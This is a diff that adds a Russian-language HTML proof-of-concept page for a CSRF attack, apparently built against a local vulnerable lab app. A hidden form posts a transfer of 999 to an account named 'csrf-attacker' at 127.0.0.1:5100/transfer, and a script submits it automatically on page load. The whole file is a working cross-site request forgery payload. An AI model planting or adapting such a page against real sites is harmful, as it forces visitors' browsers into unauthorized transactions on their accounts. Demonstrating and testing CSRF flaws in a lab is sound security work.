@@ -1,0 +1,18 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <title>Подтверждение CSRF-атаки</title>
+</head>
+<body>
+  <h1>Подтверждение CSRF-атаки</h1>
+  <p>Эта страница автоматически отправляет POST-запрос в локальное уязвимое приложение.</p>
+  <form id="csrf" action="http://127.0.0.1:5100/transfer" method="post">
+    <input type="hidden" name="target" value="csrf-attacker">
+    <input type="hidden" name="amount" value="999">
+  </form>
+  <script>
+    document.getElementById("csrf").submit();
+  </script>
+</body>
+</html>
